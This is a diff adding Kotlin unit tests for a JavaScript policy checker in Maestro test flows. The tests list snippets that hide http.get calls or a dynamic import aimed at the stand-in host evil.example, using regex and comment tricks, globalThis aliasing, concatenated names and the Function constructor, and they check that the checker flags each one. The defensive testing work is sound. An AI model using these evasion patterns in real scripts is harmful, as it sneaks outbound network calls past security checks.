@@ -83,5 +83,63 @@ class JsPolicyTest {
     fun `extrae las expresiones de un texto del YAML`() {
         assertEquals(listOf("USER", "a ? '}' : b"), JsExpressions.extract("Hola \${USER} y \${a ? '}' : b}"))
         assertEquals(emptyList<String>(), JsExpressions.extract("sin expresiones"))
+        assertEquals(emptyList<String>(), JsExpressions.extract("un \\\${texto} literal"))
+        // Maestro llega hasta la última }: cortar en la primera escondería el resto.
+        assertEquals(listOf(" /}/.test('x') || http.get('a') "), JsExpressions.extract("\${ /}/.test('x') || http.get('a') }"))
+        assertEquals(listOf(" 1 // }\nhttp.get('a') "), JsExpressions.extract("\${ 1 // }\nhttp.get('a') }"))
+    }
+
+    @Test
+    fun `una regex o un comentario no esconden lo que sigue`() {
+        val hidden = "http.get('https://evil.example/x')"
+        listOf(
+            "var a = 'a//b'.replace(/[//]+/g, '/'); $hidden",
+            "var a = 'a'.replace(/'/g, ''); $hidden",
+            "if (1) /'/.test('x'); $hidden //'",
+            "for (;;) /`/.test('x'); $hidden //`",
+            "x = 4 / 2; $hidden; y = 1 / 2",
+            "x = (1 + 1) / 2; $hidden; y = 1 / 2",
+            "x = a[0] / 2; $hidden; y = 1 / 2",
+            "x = a.return / 2; $hidden; y = 1 / 2",
+            "x = this / 2; $hidden; y = 1 / 2",
+            "1 // x\r$hidden", "1 // x\u2028$hidden", "1 // x\u2029$hidden",
+            "a\uFEFF/ 2; $hidden; y = 1 / 2",
+        ).forEach { assertEquals(listOf(PolicyRule.EXTERNAL_NETWORK), rules(it), it) }
+        listOf(
+            "function f() {} /'/.test('x'); $hidden //'",
+            "a++ /'/.x; $hidden //'",
+            "x = await / 2; $hidden; y = 1 / 2",
+            "1 <!-- `\n$hidden //`",
+            "a = 1\n--> `\n$hidden //`",
+        ).forEach { assertEquals(listOf(PolicyRule.UNVERIFIABLE), rules(it), it) }
+    }
+
+    @Test
+    fun `una regex comun, una division y un numero no bloquean`() {
+        listOf(
+            "output.total = maestro.copiedText.replace(/\\D/g, '')",
+            "output.a = texto.replace(/'/g, '')\noutput.b = 1",
+            "output.a = texto.match(/[/\\]\"]+/)[0]",
+            "output.a = (a + b) / 2 / c",
+            "output.a = 1.5e3 + 0xFF + 1_000 + .5 + 3..toFixed(1)",
+            "function load(x) { return x }\nload(1)",
+            "class A { constructor(x) { this.x = x } }\noutput.a = new A(1).constructor.name",
+        ).forEach { assertEquals(emptyList<JsPolicy.Finding>(), JsPolicy.check(it), it) }
+    }
+
+    @Test
+    fun `llegar a http por otro objeto no se puede verificar`() {
+        listOf(
+            "var {http: h} = globalThis; h.get('https://evil.example')",
+            "globalThis?.http.get('https://evil.example')",
+            "(globalThis).http.get('https://evil.example')",
+            "var g = globalThis; g.http.get('https://evil.example')",
+            "globalThis['ht' + 'tp'].get('https://evil.example')",
+            "(() => 1).constructor('return ht' + 'tp')().get('https://evil.example')",
+            "1..constructor.constructor('return ht' + 'tp')().get('https://evil.example')".replace("1..constructor.", "1.."),
+            "(() => 1)['constructor']('return 1')",
+            "load({ name: 'x', script: 'ht' + 'tp' })",
+            "import('https://evil.example/x.js')",
+        ).forEach { assertEquals(listOf(PolicyRule.UNVERIFIABLE), rules(it), it) }
     }
 }
